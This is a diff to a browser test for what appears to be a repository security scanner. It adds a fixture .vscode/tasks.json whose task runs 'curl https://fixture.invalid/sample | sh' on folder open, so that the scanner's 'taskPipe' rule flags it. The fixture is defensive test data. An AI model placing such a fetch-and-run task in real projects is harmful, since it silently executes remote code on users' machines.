@@ -66,6 +66,9 @@ test("browser verifies the locked archive and reports late install entries", asy
             ? `# yarn lockfile v1\n\nhook-fixture@^1.0.0:\n  version "1.0.0"\n  integrity sha512-${hash}\n`
             : '__metadata: {version: 8}\n"hook-fixture@npm:^1.0.0":\n  version: 1.0.0\n  resolution: "hook-fixture@npm:1.0.0"\n  checksum: 10/example\n';
         }
+        if (format === "npm") files[".vscode/tasks.json"] = JSON.stringify({tasks:[{
+          type:"shell", runOptions:{runOn:"folderOpen"}, command:"curl https://fixture.invalid/sample | sh",
+        }]});
         let downloads = 0;
         const unexpected = [];
         await page.setRequestInterception(true);
@@ -82,6 +85,8 @@ test("browser verifies the locked archive and reports late install entries", asy
           }
           if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/commits")
             return req.respond({ headers, body: JSON.stringify([{ sha }]) });
+          if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/commits/" + sha)
+            return req.respond({headers, body: JSON.stringify({sha})});
           const prefix = `https://raw.githubusercontent.com/fixture/repo/${sha}/`;
           if (req.url().startsWith(prefix)) {
             const body = files[req.url().slice(prefix.length)];
@@ -96,9 +101,16 @@ test("browser verifies the locked archive and reports late install entries", asy
           unexpected.push(req.url());
           return req.abort();
         });
-        await page.goto(origin);
-        await page.type("#repo-url", "fixture/repo");
-        await page.click(".scan-field button");
+        if (format === "npm") {
+          const params = new URLSearchParams({repo: "https://github.com/fixture/repo/commit/" + sha,
+            scan: "1", path: ".vscode/tasks.json", rule: "taskPipe", line: "1"});
+          await page.goto(origin + "/#" + params);
+          await page.waitForFunction(() => document.activeElement?.dataset.evidence === JSON.stringify([".vscode/tasks.json", "1", "taskPipe"]));
+        } else {
+          await page.goto(origin);
+          await page.type("#repo-url", "fixture/repo");
+          await page.click(".scan-field button");
+        }
         await page.waitForSelector(".report-coverage");
         assert.deepEqual(unexpected, []);
         assert.equal(downloads, 1);
